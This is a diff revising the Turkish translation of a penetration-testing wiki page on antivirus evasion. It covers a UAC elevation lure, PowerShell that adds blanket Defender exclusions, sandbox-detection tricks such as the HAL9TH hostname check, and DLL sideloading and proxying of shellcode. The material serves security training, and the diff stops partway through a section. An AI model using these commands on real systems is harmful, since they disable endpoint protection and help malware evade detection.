@@ -1,21 +1,21 @@
-# Antivirus (AV) Atlatma
+# <span class="translation-source-anchor" id="antivirus-av-atlatma"></span><span class="translation-source-anchor" id="antivirus-av-bypass"></span>Antivirüs (AV) Atlatma
 
 {{#include ../banners/hacktricks-training.md}}
 
-**Bu sayfa ilk olarak** [**@m2rc_p**](https://twitter.com/m2rc_p)** tarafından yazılmıştır!**
+**Bu sayfa ilk olarak** [**@m2rc_p**](https://twitter.com/m2rc_p)**!** tarafından yazıldı
 
-## Defender'ı Durdurma
+## <span class="translation-source-anchor" id="stop-defender"></span>Defender'ı durdurma
 
-- [defendnot](https://github.com/es3n1n/defendnot): Windows Defender'ın çalışmasını durduran bir araç.
-- [no-defender](https://github.com/es3n1n/no-defender): Başka bir AV gibi davranarak Windows Defender'ın çalışmasını durduran bir araç.
+- [defendnot](https://github.com/es3n1n/defendnot): Windows Defender'ın çalışmasını durdurmaya yönelik bir araç.
+- [no-defender](https://github.com/es3n1n/no-defender): Başka bir antivirüsü taklit ederek Windows Defender'ın çalışmasını durdurmaya yönelik bir araç.
 - [Yöneticiyseniz Defender'ı devre dışı bırakın](basic-powershell-for-pentesters/README.md)
 
-### Defender'a müdahale etmeden önce yükleyici tarzı UAC tuzağı
+### <span class="translation-source-anchor" id="installer-style-uac-bait-before-tampering-with-defender"></span>Defender'a müdahale etmeden önce yükleyici tarzı UAC tuzağı
 
-Oyun hileleri gibi görünen herkese açık loader'lar genellikle önce **kullanıcıdan yükseltme ister**, ardından Defender'ı etkisiz hâle getiren imzasız Node.js/Nexe yükleyicileri olarak gelir. İşleyiş basittir:
+Oyun hilesi görünümündeki herkese açık yükleyiciler genellikle imzasız Node.js/Nexe yükleyicileri olarak dağıtılır; bunlar önce **kullanıcıdan yükseltme izni ister** , ancak bundan sonra Defender'ı etkisiz hâle getirir. İşleyiş basittir:
 
-1. `net session` ile yönetici bağlamını kontrol edin. Komut yalnızca çağıran kullanıcı yönetici haklarına sahipse başarılı olur; başarısız olması, loader'ın standart kullanıcı olarak çalıştığını gösterir.
-2. Orijinal komut satırını korurken beklenen UAC onay istemini tetiklemek için kendisini `RunAs` fiiliyle hemen yeniden başlatın.
+1. `net session` komutuyla yönetici bağlamı olup olmadığını denetler. Komut yalnızca çağıran işlem yönetici haklarına sahipse başarılı olur; başarısızlık, yükleyicinin standart kullanıcı olarak çalıştığını gösterir.
+2. Özgün komut satırını korurken beklenen UAC izin istemini tetiklemek için kendisini hemen `RunAs` fiiliyle yeniden başlatır.
 
 ```powershell
 if (-not (net session 2>$null)) {
@@ -24,11 +24,11 @@ if (-not (net session 2>$null)) {
 }
 ```
 
-Kurbanlar zaten “cracked” yazılım yüklediklerine inandığından istem genellikle kabul edilir ve böylece malware, Defender ilkesini değiştirmek için ihtiyaç duyduğu hakları elde eder.<sup>[[26]](#references)</sup>
+Kurbanlar zaten “korsan” yazılım yüklediklerini düşündüklerinden, istem genellikle kabul edilir ve böylece kötü amaçlı yazılım Defender ilkesini değiştirmek için ihtiyaç duyduğu hakları elde eder.<sup>[[26]](#references)</sup>
 
-### Her sürücü harfi için `MpPreference` genel dışlamaları
+### <span class="translation-source-anchor" id="her-sürücü-harfi-için-mppreference-genel-dışlamaları"></span><span class="translation-source-anchor" id="blanket-mppreference-exclusions-for-every-drive-letter"></span>Her sürücü harfi için kapsamlı `MpPreference` istisnaları
 
-Yetki yükseltildikten sonra GachiLoader tarzı zincirler, hizmeti doğrudan devre dışı bırakmak yerine Defender’ın kör noktalarını en üst düzeye çıkarır. Loader önce GUI watchdog sürecini sonlandırır (`taskkill /F /IM SecHealthUI.exe`), ardından her kullanıcı profilinin, sistem dizininin ve çıkarılabilir diskin taranamaz hâle gelmesi için **son derece geniş kapsamlı dışlamalar** ekler:
+Yükseltilmiş yetkiler elde edildiğinde, GachiLoader tarzı zincirler hizmeti tamamen devre dışı bırakmak yerine Defender'ın kör noktalarını en üst düzeye çıkarır. Yükleyici önce grafik arayüzün izleme sürecini sonlandırır (`taskkill /F /IM SecHealthUI.exe`), ardından her kullanıcı profilini, sistem dizinini ve çıkarılabilir diski taranamaz hâle getirmek için **son derece geniş kapsamlı istisnalar** ekler:
 
 ```powershell
 $targets = @('C:\Users\', 'C:\ProgramData\', 'C:\Windows\')
@@ -37,46 +37,46 @@ $targets | Sort-Object -Unique | ForEach-Object { Add-MpPreference -ExclusionPat
 Add-MpPreference -ExclusionExtension '.sys'
 ```
 
-Key observations:
+Önemli gözlemler:
 
-- Döngü, bağlı tüm dosya sistemlerini (D:\, E:\, USB bellekler vb.) tarar; bu nedenle diskin herhangi bir yerine bırakılan **gelecekteki payload'lar yok sayılır**.
-- `.sys` uzantısı hariç tutulduğu için saldırganlar, Defender'a yeniden dokunmadan daha sonra imzasız sürücüler yükleme seçeneğini saklı tutar.
-- Tüm değişiklikler `HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions` altında yapılır. Böylece sonraki aşamalar, UAC'yi yeniden tetiklemeden istisnaların kalıcı olduğunu doğrulayabilir veya kapsamını genişletebilir.
+- Döngü, bağlı her dosya sistemini (D:\, E:\, USB bellekler vb.) dolaşarak **diskin herhangi bir yerine bırakılacak gelecekteki tüm yüklerin yok sayılmasını** sağlar.
+- `.sys` uzantısı istisnası ileriye dönüktür; saldırganlar, Defender'a yeniden müdahale etmeden daha sonra imzasız sürücüler yükleme seçeneğini saklı tutar.
+- Tüm değişiklikler `HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions` altında yapılır; böylece sonraki aşamalar, istisnaların kalıcı olduğunu doğrulayabilir veya UAC'yi yeniden tetiklemeden bunları genişletebilir.
 
-Hiçbir Defender hizmeti durdurulmadığından, yüzeysel durum denetimleri “antivirüs etkin” demeye devam eder; oysa gerçek zamanlı inceleme bu yolları hiç denetlemez.<sup>[[26]](#references)</sup>
+Defender hizmeti durdurulmadığından, basit sağlık denetimleri gerçek zamanlı inceleme bu yolları hiç denetlemese bile “antivirüs etkin” raporlamaya devam eder.<sup>[[26]](#references)</sup>
 
-## **AV Evasion Metodolojisi**
+## <span class="translation-source-anchor" id="av-evasion-metodolojisi"></span><span class="translation-source-anchor" id="av-evasion-methodology"></span>**AV'den Kaçınma Yöntemleri**
 
-Günümüzde AV'ler, bir dosyanın kötü amaçlı olup olmadığını belirlemek için farklı yöntemler kullanır: statik tespit, dinamik analiz ve daha gelişmiş EDR'lerde davranış analizi.
+Günümüzde antivirüsler bir dosyanın kötü amaçlı olup olmadığını kontrol etmek için farklı yöntemler kullanır: statik algılama, dinamik analiz ve daha gelişmiş EDR'lerde davranışsal analiz.
 
-### **Statik tespit**
+### <span class="translation-source-anchor" id="statik-tespit"></span><span class="translation-source-anchor" id="static-detection"></span>**Statik algılama**
 
-Statik tespit; bir ikili dosya veya betikte bilinen kötü amaçlı dizeleri ya da bayt dizilerini işaretleyerek ve dosyanın kendisinden bilgiler (ör. dosya açıklaması, şirket adı, dijital imzalar, simge, sağlama toplamı vb.) çıkararak gerçekleştirilir. Bu nedenle bilinen herkese açık araçları kullanmak, yakalanma olasılığınızı artırabilir; çünkü bu araçlar muhtemelen analiz edilmiş ve kötü amaçlı olarak işaretlenmiştir. Bu tür tespitlerden kaçınmanın birkaç yolu vardır:
+Statik algılama; ikili dosya veya betiklerde bilinen kötü amaçlı dizeleri ya da bayt dizilerini işaretleyerek ve ayrıca dosyanın kendisinden bilgi çıkararak (ör. dosya açıklaması, şirket adı, dijital imzalar, simge, sağlama toplamı vb.) gerçekleştirilir. Bu nedenle, bilinen herkese açık araçları kullanmak daha kolay yakalanmanıza yol açabilir; çünkü bu araçlar muhtemelen analiz edilmiş ve kötü amaçlı olarak işaretlenmiştir. Bu tür algılamayı aşmanın birkaç yolu vardır:
 
 - **Şifreleme**
 
-İkili dosyayı şifrelerseniz AV'nin programınızı tespit etmesi mümkün olmaz; ancak programın şifresini bellekte çözerek çalıştıracak bir tür loader gerekir.
+İkili dosyayı şifrelerseniz AV programlarının programınızı algılaması mümkün olmaz; ancak programın şifresini bellekte çözüp çalıştırmak için bir tür yükleyiciye ihtiyacınız olur.
 
-- **Obfuscation**
+- **Gizleme**
 
-Bazen AV'yi atlatmak için ikili dosyanızdaki veya betiğinizdeki bazı dizeleri değiştirmek yeterlidir; ancak neyi obfuscate etmeye çalıştığınıza bağlı olarak bu işlem zaman alabilir.
+Bazen ikili dosyanızdaki veya betiğinizdeki bazı dizeleri değiştirerek AV taramasını aşmanız yeterlidir; ancak karartmaya çalıştığınız şeye bağlı olarak bu işlem zaman alabilir.
 
 - **Özel araçlar**
 
-Kendi araçlarınızı geliştirirseniz bilinen kötü amaçlı imzalar olmaz; ancak bu çok fazla zaman ve çaba gerektirir.
+Kendi araçlarınızı geliştirirseniz bilinen kötü amaçlı imzalar bulunmaz; ancak bu çok fazla zaman ve çaba gerektirir.
 
 > [!TIP]
-> Windows Defender'ın statik tespitini kontrol etmenin iyi bir yolu [ThreatCheck](https://github.com/rasta-mouse/ThreatCheck) kullanmaktır. Bu araç, dosyayı birden fazla parçaya böler ve ardından Defender'dan her parçayı ayrı ayrı taramasını ister. Böylece ikili dosyanızdaki hangi dizelerin veya baytların işaretlendiğini tam olarak görebilirsiniz.
+> Windows Defender'ın statik algılamasına karşı denetleme yapmak için iyi bir araç [ThreatCheck](https://github.com/rasta-mouse/ThreatCheck)'tir. Dosyayı birden çok parçaya böler ve ardından Defender'dan her parçayı ayrı ayrı taramasını ister; böylece ikili dosyanızda hangi dizelerin veya baytların işaretlendiğini tam olarak görebilirsiniz.
 
-Pratik AV Evasion hakkında olan bu [YouTube oynatma listesini](https://www.youtube.com/playlist?list=PLj05gPj8rk_pkb12mDe4PgYZ5qPxhGKGf) incelemenizi kesinlikle öneririm.
+Pratik AV atlatma hakkında bu [YouTube oynatma listesini](https://www.youtube.com/playlist?list=PLj05gPj8rk_pkb12mDe4PgYZ5qPxhGKGf) incelemenizi şiddetle tavsiye ederim.
 
-### Statik sınıflandırıcılar için çevrimdışı PE özellik testleri
+### <span class="translation-source-anchor" id="statik-sınıflandırıcılar-için-çevrimdışı-pe-özellik-testleri"></span><span class="translation-source-anchor" id="offline-pe-feature-tests-for-static-classifiers"></span>Statik sınıflandırıcılar için çevrimdışı PE özelliği testleri
 
-Paketlenmiş veya şifrelenmiş payload baytları, statik sınıflandırıcının kullandığı girdilerden yalnızca biridir. EMBER2024; import, export, bölüm, başlık ve Authenticode verileri dahil olmak üzere PE özelliklerini çıkarır.<sup>[[48]](#references)</sup> Bir loader denemesinde, zararsız görünen 141 import eklemek EMBER2024'ün kötü amaçlılık puanını %93 düşürürken, kötü amaçlı yazılımlarla ilişkilendirilen import'lar puanı yükseltti. Bu sonuç, söz konusu model ve örnekler için geçerlidir; belirli bir AV/EDR ürününü güvenilir şekilde atlatma yöntemi değildir.<sup>[[50]](#references)</sup>
+Paketlenmiş veya şifrelenmiş yük baytları, statik sınıflandırıcıya sağlanan girdilerden yalnızca biridir. EMBER2024; içe aktarımlar, dışa aktarımlar, bölümler, başlıklar ve Authenticode verileri dâhil olmak üzere PE özelliklerini çıkarır.<sup>[[48]](#references)</sup> Bir yükleyici deneyinde, 141 zararsız görünümlü içe aktarım eklemek EMBER2024'ün kötü amaçlı yazılım puanını %93 düşürürken, kötü amaçlı yazılımla ilişkili içe aktarımlar puanı yükseltti. Bu, söz konusu model ve örnekler için elde edilmiş bir sonuçtur; belirli bir AV/EDR ürününü güvenilir biçimde atlatmanın yolu değildir.<sup>[[50]](#references)</sup>
 
-Yetkili bir loader testi için payload'ı ve çalıştırma yolunu sabit tutun, her varyantta yalnızca amaçlanan bir derleme değişkenini değiştirin ve puanları çevrimdışı karşılaştırın. Derleme değişikliği birden fazla özellik grubunu etkileyebileceğinden, ortaya çıkan PE özelliklerini inceleyin.<sup>[[49]](#references)[[50]](#references)</sup> Amaçlanan import'ların IAT'de kalması için seçilen Win32 API'lerini erişilebilir koddan çağırın. Seçimi değiştirin ve çağrı noktalarını derlemeler arasında dağıtın; imzaya dönüşebilecek sabit bir kamuflaj işlevi oluşturmayın. Deneyde geçerli kod imzalama, export girdileri ve `.pdata` boyutunu artıran daha fazla işlev kullanıldığında puanların düştüğü de raporlandı; geçersiz imzalamanın etkisi azdı ve `.pdata` etkisi küçüktü.<sup>[[50]](#references)</sup>
+Yetkili bir yükleyici testi için yükü ve yürütme yolunu sabit tutun, her varyantta değiştirmek istediğiniz tek bir derleme değişkenini değiştirin ve puanları çevrimdışı karşılaştırın. Derleme değişikliği birden fazla özellik grubunu etkileyebileceğinden ortaya çıkan PE özelliklerini inceleyin.<sup>[[49]](#references)[[50]](#references)</sup> İstenen içe aktarımları IAT'de tutmak için seçilen Win32 API'lerini erişilebilir koddan çağırın. Seçimi değiştirin ve çağrı noktalarını derlemelere dağıtın; imzaya dönüşebilecek sabit bir kamuflaj işlevi oluşturmayın. Deneyde ayrıca geçerli kod imzalama, dışa aktarım girdileri ve `.pdata`'yı genişleten daha fazla işlev kullanıldığında puanların düştüğü bildirildi; geçersiz imzalamanın etkisi azdı ve `.pdata` etkisi küçüktü.<sup>[[50]](#references)</sup>
 
-`thrember` paketi özellik çıkarma ve kıyaslama modelleri sağlar. Paketi kurduktan sonra, mevcut bir `models` diziniyle `thrember.download_models("models")` komutunu kullanın; ardından puanlayıcıyı bu dizinin üst dizininden çalıştırın: indirme yardımcı işlevi çalışma dizinini değiştirir. PE sınıflandırıcısı, derlemeleri bir tarama hizmetine göndermeden bir dizindeki derlemelere puan verebilir:<sup>[[48]](#references)</sup>
+`thrember` paketi, özellik çıkarımı ve kıyaslama modelleri sağlar. Paketi yükledikten sonra, mevcut bir `models` diziniyle `thrember.download_models("models")` komutunu kullanın; ardından puanlayıcıyı üst dizininden çalıştırın: indirme yardımcısı geçerli çalışma dizinini değiştirir. PE sınıflandırıcısı, derlemelerin bulunduğu bir dizini tarama hizmetine göndermeden puanlayabilir:<sup>[[48]](#references)</sup>
 
 ```python
 from pathlib import Path
@@ -88,48 +88,48 @@ for sample in sorted(Path("builds").glob("*.exe")):
     print(sample, thrember.predict_sample(model, sample.read_bytes()))
 ```
 
-Karşılaştırma boyunca model ve feature-extractor sürümlerini sabit tutun. Daha düşük bir offline puan, yalnızca bu classifier'ın değiştirilen binary'ye nasıl tepki verdiğini gösterir; davranışsal analizden, emülasyondan veya bir vendor'ın farklı modelinden kaçıldığını kanıtlamaz.<sup>[[49]](#references)[[50]](#references)</sup> [Virtualized payloads'ta build başına polymorphism ve outer-binary camouflage](virtualized-payload-execution.md#camouflaging-the-outer-go-executable) için ayrı execution modeline bakın.
+Karşılaştırma sırasında model ve özellik çıkarıcı sürümlerini sabit tutun. Daha düşük bir çevrimdışı puan, yalnızca bu sınıflandırıcının değiştirilen ikili dosyaya nasıl tepki verdiğini gösterir; davranış analizini, emülasyonu, veya bir satıcının farklı modelini atlatmayı kanıtlamaz.<sup>[[49]](#references)[[50]](#references)</sup> [Sanallaştırılmış yüklerde derleme başına polimorfizm ve dış ikili dosya kamuflajı](virtualized-payload-execution.md#camouflaging-the-outer-go-executable) için ayrı yürütme modeline bakın.
 
-### **Dinamik analiz**
+### <span class="translation-source-anchor" id="dynamic-analysis"></span>**Dinamik analiz**
 
-Dinamik analiz, AV'nin binary'nizi bir sandbox'ta çalıştırıp kötü amaçlı etkinlikleri (ör. tarayıcınızın parolalarını çözmeye ve okumaya çalışmak, LSASS üzerinde minidump almak vb.) izlemesidir. Bu kısımla çalışmak biraz daha zor olabilir, ancak sandbox'lardan kaçınmak için yapabileceğiniz bazı şeyler şunlardır:
+Dinamik analiz, antivirüsün ikili dosyanızı bir korumalı alanda çalıştırıp kötü amaçlı etkinlikleri (ör. tarayıcı parolalarınızın şifresini çözmeye ve okumaya çalışması, LSASS üzerinde minidump alması vb.) izlemesidir. Bu bölümde çalışmak biraz daha zor olabilir, ancak korumalı alanları atlatmak için yapabileceğiniz bazı şeyler şunlardır.
 
-- **Çalıştırmadan önce bekletme** Uygulanma biçimine bağlı olarak bu, AV'nin dinamik analizini atlatmanın harika bir yolu olabilir. AV'lerin dosyaları taramak için kullanıcı iş akışını kesintiye uğratmayacak kadar kısa süreleri vardır; bu nedenle uzun süre bekletmek binary analizini aksatabilir. Sorun şu ki birçok AV sandbox'ı, uygulanma biçimine bağlı olarak beklemeyi atlayabilir.
-- **Makinenin kaynaklarını kontrol etme** Sandbox'ların genellikle kullanabilecekleri kaynaklar çok kısıtlıdır (ör. < 2GB RAM); aksi takdirde kullanıcının makinesini yavaşlatabilirler. Ayrıca burada oldukça yaratıcı olabilirsiniz; örneğin CPU sıcaklığını, hatta fan hızlarını kontrol edebilirsiniz. Sandbox'ta her şey uygulanmış olmayacaktır.
-- **Makineye özgü kontroller** İş istasyonu "contoso.local" etki alanına katılmış bir kullanıcıyı hedeflemek istiyorsanız, bilgisayarın etki alanının belirttiğinizle eşleşip eşleşmediğini kontrol edebilirsiniz. Eşleşmiyorsa programınızdan çıkabilirsiniz.
+- **Çalıştırmadan önce bekletme** Uygulama şekline bağlı olarak bu, antivirüsün dinamik analizini atlatmanın harika bir yolu olabilir. Antivirüslerin dosyaları taramak için çok kısa bir süresi vardır; aksi hâlde kullanıcının iş akışı kesintiye uğrar. Bu nedenle uzun süreli beklemeler, ikili dosyaların analizini sekteye uğratabilir. Sorun şu ki, birçok antivirüs korumalı alanı, uygulama şekline bağlı olarak bekleme süresini atlayabilir.
+- **Makinenin kaynaklarını denetleme** Korumalı alanlarda genellikle kullanılabilir kaynak çok azdır (ör. < 2 GB RAM); aksi hâlde kullanıcının makinesini yavaşlatabilirler. Burada yaratıcılığınızı da konuşturabilirsiniz; örneğin CPU sıcaklığını, hatta fan hızlarını denetleyebilirsiniz. Korumalı alanda her şey uygulanmış olmayabilir.
+- **Makineye özgü denetimler** Örneğin, "contoso.local" etki alanına katılmış bir kullanıcının iş istasyonunu hedeflemek istiyorsanız, bilgisayarın etki alanının belirttiğinizle eşleşip eşleşmediğini denetleyebilirsiniz. Eşleşmiyorsa programınızdan çıkmasını sağlayabilirsiniz.
 
-Microsoft Defender Sandbox bilgisayar adının HAL9TH olduğu ortaya çıktı. Bu nedenle malware'inizde çalıştırılmadan önce bilgisayar adını kontrol edebilirsiniz. Ad HAL9TH ile eşleşiyorsa Defender sandbox'ının içindesiniz demektir; bu durumda programınızdan çıkabilirsiniz.
+Microsoft Defender'ın korumalı alan bilgisayar adının HAL9TH olduğu ortaya çıktı. Bu nedenle, kötü amaçlı yazılımınızda çalıştırılmadan önce bilgisayar adını denetleyebilirsiniz. Ad HAL9TH ile eşleşiyorsa Defender'ın korumalı alanında olduğunuz anlamına gelir; bu durumda programınızdan çıkmasını sağlayabilirsiniz.
 
 <figure><img src="../images/image (209).png" alt=""><figcaption><p>kaynak: <a href="https://youtu.be/StSLxFbVz0M?t=1439">https://youtu.be/StSLxFbVz0M?t=1439</a></p></figcaption></figure>
 
-Sandbox'lara karşı kullanılabilecek [@mgeeky](https://twitter.com/mariuszbit) imzalı başka çok iyi ipuçları
+Korumalı alanlara karşı koymaya yönelik [@mgeeky](https://twitter.com/mariuszbit)'den başka gerçekten iyi ipuçları
 
 <figure><img src="../images/image (248).png" alt=""><figcaption><p><a href="https://discord.com/servers/red-team-vx-community-1012733841229746240">Red Team VX Discord</a> #malware-dev kanalı</p></figcaption></figure>
 
-Bu gönderide daha önce söylediğimiz gibi, **public tools** eninde sonunda **tespit edilir**. Bu yüzden kendinize şunu sormalısınız:
+Bu yazıda daha önce de belirttiğimiz gibi, **herkese açık araçlar** eninde sonunda **tespit edilir**; bu yüzden kendinize şu soruyu sormalısınız:
 
-Örneğin, LSASS dump'ı almak istiyorsanız **gerçekten mimikatz kullanmanız gerekiyor mu**? Yoksa daha az bilinen ve LSASS dump'ı alan başka bir projeyi kullanabilir misiniz?
+Örneğin LSASS dökümü almak istiyorsanız, **gerçekten mimikatz kullanmanız gerekiyor mu**? Yoksa daha az bilinen ve LSASS dökümü alabilen başka bir proje kullanabilir misiniz?
 
-Muhtemelen doğru yanıt ikincisidir. Örnek olarak mimikatz'ı ele alırsak, AV'ler ve EDR'ler tarafından en çok işaretlenen malware'lerden biridir. Projenin kendisi harika olsa da AV'lerden kaçınmak için onunla çalışmak tam bir kâbustur. Bu nedenle, elde etmeye çalıştığınız şey için alternatifler arayın.
+Doğru yanıt muhtemelen ikincisidir. Mimikatz'ı örnek alırsak, antivirüsler ve EDR'ler tarafından en çok işaretlenen kötü amaçlı yazılımlardan biridir; belki de en çok işaretlenenidir. Projenin kendisi çok etkileyici olsa da antivirüsleri atlatmak için onunla çalışmak tam bir kâbustur. Bu nedenle, yapmaya çalıştığınız şey için alternatifler arayın.
 
 > [!TIP]
-> Evasion amacıyla payload'larınızı değiştirirken Defender'da **otomatik örnek gönderimini kapattığınızdan** emin olun. Ayrıca uzun vadede evasion elde etmek istiyorsanız lütfen **VIRUSTOTAL'A YÜKLEMEYİN**. Payload'ınızın belirli bir AV tarafından tespit edilip edilmediğini kontrol etmek istiyorsanız, onu bir VM'ye kurun, otomatik örnek gönderimini kapatmaya çalışın ve sonuçtan memnun kalana kadar orada test edin.
+> Kaçınma amacıyla yüklerinizi değiştirirken Defender'da **otomatik örnek gönderimini kapatmayı** unutmayın. Ayrıca lütfen, uzun vadede tespit edilmekten kaçınmayı hedefliyorsanız **VIRUSTOTAL'A KESİNLİKLE YÜKLEMEYİN** . Yükünüzün belirli bir antivirüs tarafından tespit edilip edilmediğini denetlemek istiyorsanız, antivirüsü bir sanal makineye kurun, otomatik örnek gönderimini kapatmaya çalışın ve sonuçtan memnun kalana kadar orada test edin.
 
-## EXEs vs DLLs
+## <span class="translation-source-anchor" id="exes-vs-dlls"></span>EXE'ler ve DLL'ler
 
-Mümkün olduğunda evasion için her zaman **DLL kullanmaya öncelik verin**. Deneyimlerime göre DLL dosyaları genellikle **çok daha az tespit edilir** ve analiz edilir. Bu nedenle, payload'ınız DLL olarak çalışmanın bir yoluna sahipse, bazı durumlarda tespit edilmekten kaçınmak için kullanabileceğiniz çok basit bir yöntemdir.
+Mümkün olduğunda, kaçınma amacıyla daima **DLL kullanmaya öncelik verin**. Deneyimlerime göre DLL dosyaları genellikle **çok daha az tespit edilir** ve analiz edilir. Bu nedenle, yükünüz DLL olarak çalışabiliyorsa, bazı durumlarda tespitten kaçınmak için bu oldukça basit bir yöntemdir.
 
-Bu görselde görebileceğiniz gibi, Havoc'un DLL Payload'ı antiscan.me'de 4/26 tespit oranına sahipken EXE payload'ının tespit oranı 7/26'dır.
+Bu görselde görebileceğimiz gibi, Havoc'un DLL yükünün antiscan.me'deki tespit oranı 4/26 iken EXE yükünün tespit oranı 7/26'dır.
 
-<figure><img src="../images/image (1130).png" alt=""><figcaption><p>antiscan.me'de normal bir Havoc EXE payload'ı ile normal bir Havoc DLL karşılaştırması</p></figcaption></figure>
+<figure><img src="../images/image (1130).png" alt=""><figcaption><p>antiscan.me'de normal bir Havoc EXE yükü ile normal bir Havoc DLL yükünün karşılaştırması</p></figcaption></figure>
 
-Şimdi DLL dosyalarını kullanarak daha gizli olmanızı sağlayacak bazı yöntemleri göstereceğiz.
+Şimdi, çok daha gizli çalışmanızı sağlayacak DLL dosyası püf noktalarını göstereceğiz.
 
-## DLL Sideloading & Proxying
+## <span class="translation-source-anchor" id="dll-sideloading--proxying"></span>DLL Sideloading ve Proxy Kullanımı
 
-**DLL Sideloading**, victim uygulamasını ve kötü amaçlı payload'ları yan yana konumlandırarak loader'ın kullandığı DLL arama sırasından yararlanır.
+**DLL Sideloading** , kurban uygulama ile kötü amaçlı yükleri yan yana konumlandırarak yükleyicinin kullandığı DLL arama sırasından yararlanır.
 
-DLL Sideloading'e açık programları [Siofra](https://github.com/Cybereason/siofra) ve aşağıdaki powershell script'i kullanarak kontrol edebilirsiniz:
+DLL Sideloading'e açık programları [Siofra](https://github.com/Cybereason/siofra) ve aşağıdaki PowerShell betiğini kullanarak bulabilirsiniz:
 
 ```bash
 Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForEach-Object {
@@ -138,15 +138,15 @@ Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForE
 }
 ```
 
-Bu komut, "C:\Program Files\\" içindeki DLL hijacking'e açık programların ve yüklemeye çalıştıkları DLL dosyalarının listesini verir.
+Bu komut, "C:\Program Files\\" içindeki DLL ele geçirmeye açık programların listesini ve yüklemeye çalıştıkları DLL dosyalarını çıktılar.
 
-**DLL Hijackable/Sideloadable programları kendiniz araştırmanızı** şiddetle tavsiye ederim. Bu teknik doğru uygulandığında oldukça gizlidir; ancak herkese açık olarak bilinen DLL Sideloadable programları kullanırsanız kolayca yakalanabilirsiniz.
+**DLL ele geçirmeye/sideload işlemine açık programları kendiniz araştırmanızı** şiddetle tavsiye ederim. Bu teknik doğru uygulandığında oldukça gizlidir; ancak kamuya açık şekilde bilinen DLL sideload işlemine açık programları kullanırsanız kolayca yakalanabilirsiniz.
 
-Bir programın yüklemeyi beklediği adla kötü amaçlı bir DLL yerleştirmek, payload'unuzu yüklemesini sağlamaz; çünkü program, bu DLL'nin içinde belirli fonksiyonların bulunmasını bekler. Bu sorunu çözmek için **DLL Proxying/Forwarding** adı verilen başka bir teknik kullanacağız.
+Bir programın yüklemeyi beklediği adla kötü amaçlı bir DLL yerleştirmek tek başına yükünüzü çalıştırmaz; çünkü program bu DLL'in içinde belirli işlevler bekler. Bu sorunu çözmek için **DLL Proxying/Forwarding** adı verilen başka bir teknik kullanacağız.
 
-**DLL Proxying**, bir programın yaptığı çağrıları proxy (ve kötü amaçlı) DLL'den orijinal DLL'ye aktarır. Böylece programın işlevselliği korunurken payload'unuzun çalıştırılması da sağlanır.
+**DLL Proxying** , programın proxy (ve kötü amaçlı) DLL'e yaptığı çağrıları özgün DLL'e yönlendirir; böylece programın işlevselliği korunurken yükünüzün çalıştırılmasını da sağlayabilirsiniz.
 
-[@flangvik](https://twitter.com/Flangvik/) tarafından geliştirilen [SharpDLLProxy](https://github.com/Flangvik/SharpDllProxy) projesini kullanacağım.
+[SharpDLLProxy](https://github.com/Flangvik/SharpDllProxy) projesini [@flangvik](https://twitter.com/Flangvik/)'ten kullanacağım.
 
 İzlediğim adımlar şunlardı:
 
@@ -157,7 +157,7 @@ Bir programın yüklemeyi beklediği adla kötü amaçlı bir DLL yerleştirmek,
 4. Use SharpDLLProxy to create the proxy dll (.\SharpDllProxy.exe --dll .\mimeTools.dll --payload .\demon.bin)
 ```
 
-Son komut bize 2 dosya verecek: bir DLL kaynak kodu şablonu ve yeniden adlandırılmış orijinal DLL.
+Son komut bize 2 dosya verir: bir DLL kaynak kodu şablonu ve yeniden adlandırılmış özgün DLL.
 
 <figure><img src="../images/sharpdllproxy.gif" alt=""><figcaption></figcaption></figure>
 
@@ -165,29 +165,29 @@ Son komut bize 2 dosya verecek: bir DLL kaynak kodu şablonu ve yeniden adlandı
 5. Create a new visual studio project (C++ DLL), paste the code generated by SharpDLLProxy (Under output_dllname/dllname_pragma.c) and compile. Now you should have a proxy dll which will load the shellcode you've specified and also forward any calls to the original DLL.
 ```
 
-Bunlar sonuçlar:
+Sonuçlar şöyle:
 
 <figure><img src="../images/dll_sideloading_demo.gif" alt=""><figcaption></figcaption></figure>
 
-Hem shellcode'umuz ([SGN](https://github.com/EgeBalci/sgn) ile kodlanmış) hem de proxy DLL, [antiscan.me](https://antiscan.me) üzerinde 0/26 tespit oranına sahip! Buna başarılı derim.
+Hem [SGN](https://github.com/EgeBalci/sgn) ile kodlanmış kabuk kodumuz hem de proxy DLL, [antiscan.me](https://antiscan.me)! üzerinde 0/26 algılama oranına sahip. Buna başarılı derim.
 
 <figure><img src="../images/image (193).png" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> DLL Sideloading hakkında [S3cur3Th1sSh1t'ın Twitch VOD'unu](https://www.twitch.tv/videos/1644171543) izlemenizi ve ele aldıklarımızı daha derinlemesine öğrenmek için [ippsec'in videosunu](https://www.youtube.com/watch?v=3eROsG_WNpE) izlemenizi **kesinlikle öneririm**.
+> DLL Sideloading hakkında daha fazla bilgi edinmek ve ele aldıklarımızı daha derinlemesine öğrenmek için [S3cur3Th1sSh1t'in Twitch VOD'unu](https://www.twitch.tv/videos/1644171543) ve ayrıca [ippsec'in videosunu](https://www.youtube.com/watch?v=3eROsG_WNpE) izlemenizi **şiddetle tavsiye ederim** .
 
-### Forwarded Export'ları Kötüye Kullanma (ForwardSideLoading)
+### <span class="translation-source-anchor" id="forwarded-exportları-kötüye-kullanma-forwardsideloading"></span><span class="translation-source-anchor" id="abusing-forwarded-exports-forwardsideloading"></span>Yönlendirilen Dışa Aktarımların Kötüye Kullanılması (ForwardSideLoading)
 
-Windows PE modülleri, aslında "forwarder" olan işlevleri dışa aktarabilir: dışa aktarma girdisi kodu göstermek yerine `TargetDll.TargetFunc` biçiminde bir ASCII dizgesi içerir. Bir çağıran dışa aktarılan işlevi çözümlerken Windows loader şunları yapar:
+Windows PE modülleri, aslında "forwarder" olan işlevleri dışa aktarabilir: dışa aktarım girdisi koda işaret etmek yerine `TargetDll.TargetFunc` biçiminde bir ASCII dizesi içerir. Bir çağıran dışa aktarımı çözümlerken Windows yükleyicisi şunları yapar:
 
-- Henüz yüklenmemişse `TargetDll`'yi yükler
-- `TargetFunc`'ı içinden çözümler
+- Daha önce yüklenmemişse `TargetDll`'yi yükler.
+- `TargetFunc`'i bu modülden çözümler.
 
 Anlaşılması gereken temel davranışlar:
-- `TargetDll` bir KnownDLL ise korumalı KnownDLLs namespace'inden sağlanır (ör. ntdll, kernelbase, ole32).<sup>[[15]](#references)</sup>
